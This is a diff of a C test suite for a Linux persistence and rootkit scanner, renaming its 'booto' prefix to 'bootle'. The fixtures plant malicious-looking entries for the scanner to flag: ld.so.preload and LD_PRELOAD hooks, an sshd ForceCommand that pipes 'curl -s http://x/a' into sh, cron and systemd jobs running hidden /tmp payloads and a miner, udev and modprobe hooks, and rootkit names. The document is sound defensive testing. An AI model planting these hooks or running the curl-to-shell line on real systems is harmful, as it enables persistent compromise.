@@ -15,7 +15,7 @@
 static char g_root[64];
 
 static void make_root(void) {
-    snprintf(g_root, sizeof(g_root), "/tmp/booto_preload_XXXXXX");
+    snprintf(g_root, sizeof(g_root), "/tmp/bootle_preload_XXXXXX");
     if (!mkdtemp(g_root)) {
         perror("mkdtemp");
         exit(1);
@@ -71,10 +71,10 @@ static void test_ld_preload_detection(void) {
     write_etc_file("ld.so.preload", "/lib/x86_64-linux-gnu/libazazel.so\n");
 
     preload_scan_result_t res;
-    booto_error_t err = preload_scan_rootfs(g_root, &res);
+    bootle_error_t err = preload_scan_rootfs(g_root, &res);
     remove_root();
 
-    ASSERT_INT_EQ(err, BOOTO_OK, "Preload scan must return BOOTO_OK");
+    ASSERT_INT_EQ(err, BOOTLE_OK, "Preload scan must return BOOTLE_OK");
     ASSERT_INT_EQ(res.threats_detected, 1, "Must detect active LD_PRELOAD hook");
     ASSERT_STR_EQ(res.findings[0].target_library, "/lib/x86_64-linux-gnu/libazazel.so", "Library path");
     ASSERT_STR_EQ(res.findings[0].rule_id, "PRELOAD_ACTIVE_HOOK", "Rule ID");
@@ -91,8 +91,8 @@ static void test_ld_preload_symlink_and_fifo(void) {
     ASSERT_INT_EQ(symlink("/var/lib/hook/preload.conf", p), 0, "plant absolute symlink");
 
     preload_scan_result_t res;
-    booto_error_t err = preload_scan_rootfs(g_root, &res);
-    ASSERT_INT_EQ(err, BOOTO_OK, "scan succeeds");
+    bootle_error_t err = preload_scan_rootfs(g_root, &res);
+    ASSERT_INT_EQ(err, BOOTLE_OK, "scan succeeds");
     bool hook = false;
     for (int i = 0; i < res.threats_detected; i++)
         if (strcmp(res.findings[i].rule_id, "PRELOAD_ACTIVE_HOOK") == 0 &&
@@ -103,7 +103,7 @@ static void test_ld_preload_symlink_and_fifo(void) {
     unlink(p);
     ASSERT_INT_EQ(mkfifo(p, 0644), 0, "plant FIFO");
     err = preload_scan_rootfs(g_root, &res);
-    ASSERT_TRUE(err != BOOTO_OK, "FIFO preload is an error (engine incomplete), and the scan returns");
+    ASSERT_TRUE(err != BOOTLE_OK, "FIFO preload is an error (engine incomplete), and the scan returns");
     remove_tree();
     TEST_PASS("test_ld_preload_symlink_and_fifo");
 }
@@ -114,10 +114,10 @@ static void test_ld_preload_whitespace_tokens(void) {
     write_etc_file("ld.so.preload", "a.so b.so\tc.so # comment d.so\n");
 
     preload_scan_result_t res;
-    booto_error_t err = preload_scan_rootfs(g_root, &res);
+    bootle_error_t err = preload_scan_rootfs(g_root, &res);
     remove_root();
 
-    ASSERT_INT_EQ(err, BOOTO_OK, "Preload scan must return BOOTO_OK");
+    ASSERT_INT_EQ(err, BOOTLE_OK, "Preload scan must return BOOTLE_OK");
     ASSERT_INT_EQ(res.threats_detected, 3, "Every whitespace-separated entry, none from the comment");
     ASSERT_STR_EQ(res.findings[0].target_library, "a.so", "First token");
     ASSERT_STR_EQ(res.findings[1].target_library, "b.so", "Second token");
@@ -136,10 +136,10 @@ static void test_ld_preload_long_line(void) {
     write_etc_file("ld.so.preload", line);
 
     preload_scan_result_t res;
-    booto_error_t err = preload_scan_rootfs(g_root, &res);
+    bootle_error_t err = preload_scan_rootfs(g_root, &res);
     remove_root();
 
-    ASSERT_INT_EQ(err, BOOTO_OK, "Preload scan must return BOOTO_OK");
+    ASSERT_INT_EQ(err, BOOTLE_OK, "Preload scan must return BOOTLE_OK");
     ASSERT_INT_EQ(res.threats_detected, 2, "Both entries of a >600-byte line must be reported");
     ASSERT_STR_EQ(res.findings[1].target_library, "/lib/two.so", "Entry past byte 600");
     TEST_PASS("test_ld_preload_long_line");
@@ -151,10 +151,10 @@ static void test_environment_ld_preload(void) {
     write_etc_file("environment", "PATH=\"/usr/bin:/bin\"\n# LD_PRELOAD=/lib/commented.so\nLD_PRELOAD=/lib/evil.so\n");
 
     preload_scan_result_t res;
-    booto_error_t err = preload_scan_rootfs(g_root, &res);
+    bootle_error_t err = preload_scan_rootfs(g_root, &res);
     remove_root();
 
-    ASSERT_INT_EQ(err, BOOTO_OK, "Preload scan must return BOOTO_OK");
+    ASSERT_INT_EQ(err, BOOTLE_OK, "Preload scan must return BOOTLE_OK");
     ASSERT_INT_EQ(res.threats_detected, 1, "LD_PRELOAD in etc/environment must be detected");
     ASSERT_STR_EQ(res.findings[0].target_library, "/lib/evil.so", "Environment library");
     ASSERT_STR_EQ(res.findings[0].rule_id, "PRELOAD_ENV_HOOK", "Rule ID");
@@ -169,10 +169,10 @@ static void test_unreadable_preload_is_error(void) {
     mkdir(p, 0755); // exists but read() fails with EISDIR, even as root
 
     preload_scan_result_t res;
-    booto_error_t err = preload_scan_rootfs(g_root, &res);
+    bootle_error_t err = preload_scan_rootfs(g_root, &res);
     remove_root();
 
-    ASSERT_INT_EQ(err, BOOTO_ERR_IO, "Unreadable ld.so.preload must not report clean");
+    ASSERT_INT_EQ(err, BOOTLE_ERR_IO, "Unreadable ld.so.preload must not report clean");
     TEST_PASS("test_unreadable_preload_is_error");
 }
 
@@ -188,10 +188,10 @@ static void test_oversized_conf_incomplete(void) {
     write_file("/etc/cron.d/job", "* * * * * root /tmp/.x\n");
 
     preload_scan_result_t res;
-    booto_error_t err = preload_scan_rootfs(g_root, &res);
+    bootle_error_t err = preload_scan_rootfs(g_root, &res);
     remove_tree();
 
-    ASSERT_INT_EQ(err, BOOTO_ERR_IO, "An oversized hook file leaves the scan incomplete");
+    ASSERT_INT_EQ(err, BOOTLE_ERR_IO, "An oversized hook file leaves the scan incomplete");
     ASSERT_INT_EQ(res.files_unreadable, 1, "Counted as unreadable");
     ASSERT_INT_EQ(res.threats_detected, 1, "Other files are still audited");
     ASSERT_STR_EQ(res.findings[0].rule_id, "PERSIST_CRON", "Rule ID");
@@ -200,7 +200,7 @@ static void test_oversized_conf_incomplete(void) {
 
 typedef struct {
     const char *rule, *target;
-    booto_severity_t sev;
+    bootle_severity_t sev;
 } want_t;
 
 // Exactly the findings in want, each with its target and grade, in any order.
@@ -260,10 +260,10 @@ static void test_pam_stacks(void) {
                "auth required ../../dev/shm/p.so\n");
 
     preload_scan_result_t res;
-    booto_error_t err = preload_scan_rootfs(g_root, &res);
+    bootle_error_t err = preload_scan_rootfs(g_root, &res);
     remove_tree();
 
-    ASSERT_INT_EQ(err, BOOTO_OK, "Scan must return BOOTO_OK");
+    ASSERT_INT_EQ(err, BOOTLE_OK, "Scan must return BOOTLE_OK");
     static const want_t want[] = {
         { "PERSIST_PAM_EXEC", "/usr/bin/logger", SEVERITY_MEDIUM },
         { "PERSIST_PAM_PERMIT", "pam_permit.so", SEVERITY_MEDIUM },  // anaconda
@@ -299,10 +299,10 @@ static void test_sshd_config(void) {
                "ForceCommand = /bin/sh -c 'curl -s http://x/a | sh'\n");
 
     preload_scan_result_t res;
-    booto_error_t err = preload_scan_rootfs(g_root, &res);
+    bootle_error_t err = preload_scan_rootfs(g_root, &res);
     remove_tree();
 
-    ASSERT_INT_EQ(err, BOOTO_OK, "Scan must return BOOTO_OK");
+    ASSERT_INT_EQ(err, BOOTLE_OK, "Scan must return BOOTLE_OK");
     static const want_t want[] = {
         { "PERSIST_SSHD_AUTHKEYS_COMMAND", "/usr/bin/sss_ssh_authorizedkeys", SEVERITY_MEDIUM },
         { "PERSIST_SSHD_FORCE_COMMAND", "/usr/bin/logger", SEVERITY_MEDIUM },
@@ -350,10 +350,10 @@ static void test_systemd_dropins_generators(void) {
     write_file("/etc/systemd/system/aud.service", "[Service]\nEnvironment=LD_AUDIT=\"/tmp/.aud.so\"\n");
 
     preload_scan_result_t res;
-    booto_error_t err = preload_scan_rootfs(g_root, &res);
+    bootle_error_t err = preload_scan_rootfs(g_root, &res);
     remove_tree();
 
-    ASSERT_INT_EQ(err, BOOTO_OK, "Scan must return BOOTO_OK");
+    ASSERT_INT_EQ(err, BOOTLE_OK, "Scan must return BOOTLE_OK");
     static const want_t want[] = {
         { "PERSIST_SYSTEMD_PRELOAD", "/usr/lib/x86_64-linux-gnu/libjemalloc.so.2", SEVERITY_MEDIUM },
         { "PERSIST_SYSTEMD_EXEC", "/tmp/.x/payload", SEVERITY_CRITICAL },
@@ -399,11 +399,11 @@ static void test_modprobe_install_hook(void) {
     write_file("/etc/modprobe.d/notconf.txt", "install foo /usr/bin/evil\n");
 
     preload_scan_result_t res;
-    booto_error_t err = preload_scan_rootfs(g_root, &res);
+    bootle_error_t err = preload_scan_rootfs(g_root, &res);
     remove_tree();
 
-    ASSERT_INT_EQ(err, BOOTO_OK, "Scan must return BOOTO_OK");
-    static const struct { const char *target; booto_severity_t sev; } want[] = {
+    ASSERT_INT_EQ(err, BOOTLE_OK, "Scan must return BOOTLE_OK");
+    static const struct { const char *target; bootle_severity_t sev; } want[] = {
         { "/usr/bin/ndctl", SEVERITY_MEDIUM },        { "/usr/bin/kworkerd", SEVERITY_MEDIUM },
         { "/sbin/modprobe", SEVERITY_CRITICAL },      { "/tmp/.evil", SEVERITY_CRITICAL },
         { "/usr/local/bin/hook", SEVERITY_CRITICAL }, { "/usr/bin/../../opt/x", SEVERITY_CRITICAL },
@@ -432,10 +432,10 @@ static void test_udev_run_hook(void) {
     write_file("/etc/udev/rules.d/70-ok.rules", "SUBSYSTEM==\"usb\", RUN+=\"/usr/bin/logger plugged\"\n");
 
     preload_scan_result_t res;
-    booto_error_t err = preload_scan_rootfs(g_root, &res);
+    bootle_error_t err = preload_scan_rootfs(g_root, &res);
     remove_tree();
 
-    ASSERT_INT_EQ(err, BOOTO_OK, "Scan must return BOOTO_OK");
+    ASSERT_INT_EQ(err, BOOTLE_OK, "Scan must return BOOTLE_OK");
     ASSERT_INT_EQ(res.threats_detected, 2, "Admin shell rule and temp-path rule; vendor sh -c and logger are fine");
     for (int i = 0; i < res.threats_detected; i++) {
         ASSERT_STR_EQ(res.findings[i].rule_id, "PERSIST_UDEV_RUN", "Rule ID");
@@ -458,10 +458,10 @@ static void test_udev_parent_path_not_hidden(void) {
                "RUN+=\"/tmp/.evil\"\nRUN+=\"/var/lib/.k/x\"\nRUN+=\"/dev/.../x\"\nRUN+=\"/usr/bin/x /tmp\"\n");
 
     preload_scan_result_t res;
-    booto_error_t err = preload_scan_rootfs(g_root, &res);
+    bootle_error_t err = preload_scan_rootfs(g_root, &res);
     remove_tree();
 
-    ASSERT_INT_EQ(err, BOOTO_OK, "Scan must return BOOTO_OK");
+    ASSERT_INT_EQ(err, BOOTLE_OK, "Scan must return BOOTLE_OK");
     ASSERT_INT_EQ(res.threats_detected, 4, "Only the hidden and temp paths; %p/.. and /tmpfiles are clean");
     for (int i = 0; i < res.threats_detected; i++) {
         ASSERT_STR_EQ(res.findings[i].rule_id, "PERSIST_UDEV_RUN", "Rule ID");
@@ -480,10 +480,10 @@ static void test_merged_usr_not_doubled(void) {
     ASSERT_INT_EQ(symlink("usr/lib", lib), 0, "Create merged-usr symlink");
 
     preload_scan_result_t res;
-    booto_error_t err = preload_scan_rootfs(g_root, &res);
+    bootle_error_t err = preload_scan_rootfs(g_root, &res);
     remove_tree();
 
-    ASSERT_INT_EQ(err, BOOTO_OK, "Scan must return BOOTO_OK");
+    ASSERT_INT_EQ(err, BOOTLE_OK, "Scan must return BOOTLE_OK");
     ASSERT_INT_EQ(res.threats_detected, 1, "/lib -> usr/lib must not double-report");
     TEST_PASS("test_merged_usr_not_doubled");
 }
@@ -505,10 +505,10 @@ static void test_persistence_sweep(void) {
                "command=\"/tmp/.b/sh\" ssh-ed25519 AAAA/tmp+key alice\nssh-ed25519 AAAA/./base64 bob\n");
 
     preload_scan_result_t res;
-    booto_error_t err = preload_scan_rootfs(g_root, &res);
+    bootle_error_t err = preload_scan_rootfs(g_root, &res);
     remove_tree();
 
-    ASSERT_INT_EQ(err, BOOTO_OK, "Scan must return BOOTO_OK");
+    ASSERT_INT_EQ(err, BOOTLE_OK, "Scan must return BOOTLE_OK");
     static const char *const want[][2] = {
         { "PERSIST_SYSTEMD_EXEC", "/tmp/.x/kworker" }, { "PERSIST_SYSTEMD_EXEC", "/usr/bin/curl" },
         { "PERSIST_CRON", "/dev/shm/miner" },          { "PERSIST_CRON", "" },
@@ -547,10 +547,10 @@ static void test_command_word_not_arguments(void) {
     write_file("/var/spool/cron/crontabs/bob", "* * * * * sh -c '/tmp/.evil'\n");
 
     preload_scan_result_t res;
-    booto_error_t err = preload_scan_rootfs(g_root, &res);
+    bootle_error_t err = preload_scan_rootfs(g_root, &res);
     remove_tree();
 
-    ASSERT_INT_EQ(err, BOOTO_OK, "Scan must return BOOTO_OK");
+    ASSERT_INT_EQ(err, BOOTLE_OK, "Scan must return BOOTLE_OK");
     static const char *const want[][2] = {
         { "PERSIST_SYSTEMD_EXEC", "/tmp/.backdoor" }, { "PERSIST_SYSTEMD_EXEC", "/var/tmp/.kit" },
         { "PERSIST_SYSTEMD_EXEC", "/.evil" },         { "PERSIST_CRON", "/tmp/.miner" },
@@ -601,11 +601,11 @@ static void test_clean_linux_hooks_graded(void) {
     write_file("/etc/udev/rules.d/92-sedexp.rules", "RUN+=\"/usr/bin/bash -c '/lib/sedexp/asedexpb'\"\n");
 
     preload_scan_result_t res;
-    booto_error_t err = preload_scan_rootfs(g_root, &res);
+    bootle_error_t err = preload_scan_rootfs(g_root, &res);
     remove_tree();
 
-    ASSERT_INT_EQ(err, BOOTO_OK, "Scan must return BOOTO_OK");
-    static const struct { const char *rule, *target; booto_severity_t sev; } want[] = {
+    ASSERT_INT_EQ(err, BOOTLE_OK, "Scan must return BOOTLE_OK");
+    static const struct { const char *rule, *target; bootle_severity_t sev; } want[] = {
         { "PRELOAD_ACTIVE_HOOK", "/usr/lib/x86_64-linux-gnu/libjemalloc.so.2", SEVERITY_MEDIUM },
         { "PRELOAD_ACTIVE_HOOK", "/usr/lib/arm-linux-gnueabihf/libarmmem-${PLATFORM}.so", SEVERITY_MEDIUM },
         { "PRELOAD_ACTIVE_HOOK", "/usr/lib/libsnoopy.so", SEVERITY_CRITICAL },
@@ -646,10 +646,10 @@ static void test_known_rootkit_files(void) {
     write_file("/usr/lib/libsystem.so", "not an IOC path");
 
     preload_scan_result_t res;
-    booto_error_t err = preload_scan_rootfs(g_root, &res);
+    bootle_error_t err = preload_scan_rootfs(g_root, &res);
     remove_tree();
 
-    ASSERT_INT_EQ(err, BOOTO_OK, "Scan must return BOOTO_OK");
+    ASSERT_INT_EQ(err, BOOTLE_OK, "Scan must return BOOTLE_OK");
     ASSERT_INT_EQ(res.threats_detected, 2, "Only the two planted IOC paths are reported");
     bool kinsing = false, jynx = false;
     for (int i = 0; i < res.threats_detected; i++) {
@@ -673,10 +673,10 @@ static void test_yara_installed_programs(void) {
     write_file("/tmp/kit", "\x7f" "ELF hooks by diamorphine");
 
     preload_scan_result_t res;
-    booto_error_t err = preload_scan_rootfs(g_root, &res);
+    bootle_error_t err = preload_scan_rootfs(g_root, &res);
     remove_tree();
 
-    ASSERT_INT_EQ(err, BOOTO_OK, "Scan must return BOOTO_OK");
+    ASSERT_INT_EQ(err, BOOTLE_OK, "Scan must return BOOTLE_OK");
     ASSERT_INT_EQ(res.threats_detected, 1, "Only the rootkit ELF directly in a swept folder is reported");
     ASSERT_STR_EQ(res.findings[0].rule_id, "BOOTO_YARA_LINUX_ROOTKIT_FAMILY", "Rule ID");
     ASSERT_INT_EQ(res.findings[0].severity, SEVERITY_HIGH, "Severity comes from the rule");
@@ -708,11 +708,11 @@ static void test_account_triage(void) {
     fclose(fp);
 
     preload_scan_result_t res;
-    booto_error_t err = preload_scan_rootfs(g_root, &res);
+    bootle_error_t err = preload_scan_rootfs(g_root, &res);
     remove_tree();
 
-    ASSERT_INT_EQ(err, BOOTO_OK, "Scan must return BOOTO_OK");
-    static const struct { const char *rule, *target; booto_severity_t sev; } want[] = {
+    ASSERT_INT_EQ(err, BOOTLE_OK, "Scan must return BOOTLE_OK");
+    static const struct { const char *rule, *target; bootle_severity_t sev; } want[] = {
         { "ACCT_UID0_ALIAS", "toor", SEVERITY_HIGH },
         { "ACCT_EMPTY_PASSWORD", "backup", SEVERITY_MEDIUM },
         { "ACCT_SUDO_NOPASSWD_ALL", "ubuntu", SEVERITY_MEDIUM },
@@ -744,10 +744,10 @@ static void test_full_table_keeps_severity(void) {
     write_file("/tmp/kit", "\x7f" "ELF hooks by diamorphine");
 
     preload_scan_result_t res;
-    booto_error_t err = preload_scan_rootfs(g_root, &res);
+    bootle_error_t err = preload_scan_rootfs(g_root, &res);
     remove_tree();
 
-    ASSERT_INT_EQ(err, BOOTO_OK, "Scan must return BOOTO_OK");
+    ASSERT_INT_EQ(err, BOOTLE_OK, "Scan must return BOOTLE_OK");
     ASSERT_TRUE(res.threats_detected > MAX_PRELOAD_THREATS, "A full table still counts the dropped match");
     ASSERT_INT_EQ(res.findings[MAX_PRELOAD_THREATS - 1].severity, SEVERITY_CRITICAL,
                   "A dropped YARA match must not regrade the last kept finding");
@@ -757,7 +757,7 @@ static void test_full_table_keeps_severity(void) {
 /* Intermediate symlinks resolve inside the target: absolute links out of it find nothing, an in-root link still works. */
 static void test_intermediate_symlinks_in_root(void) {
     TEST_START("test_intermediate_symlinks_in_root");
-    char out[] = "/tmp/booto_preload_out_XXXXXX", cmd[640], p[160];
+    char out[] = "/tmp/bootle_preload_out_XXXXXX", cmd[640], p[160];
     ASSERT_TRUE(mkdtemp(out) != NULL, "Create outside tree");
     unsigned char zero[384] = {0};
     snprintf(cmd, sizeof(cmd),
@@ -776,12 +776,12 @@ static void test_intermediate_symlinks_in_root(void) {
     ASSERT_INT_EQ(system(cmd), 0, "Plant links");
 
     preload_scan_result_t res;
-    booto_error_t err = preload_scan_rootfs(g_root, &res);
+    bootle_error_t err = preload_scan_rootfs(g_root, &res);
     remove_tree();
     snprintf(cmd, sizeof(cmd), "rm -rf '%s'", out);
     ASSERT_INT_EQ(system(cmd), 0, "Remove outside tree");
 
-    ASSERT_INT_EQ(err, BOOTO_OK, "Scan must return BOOTO_OK");
+    ASSERT_INT_EQ(err, BOOTLE_OK, "Scan must return BOOTLE_OK");
     ASSERT_INT_EQ(res.threats_detected, 1, "Nothing outside the target is reported");
     ASSERT_STR_EQ(res.findings[0].rule_id, "ACCT_WTMP_ZEROED", "wtmp found through the in-root var -> data link");
     TEST_PASS("test_intermediate_symlinks_in_root");
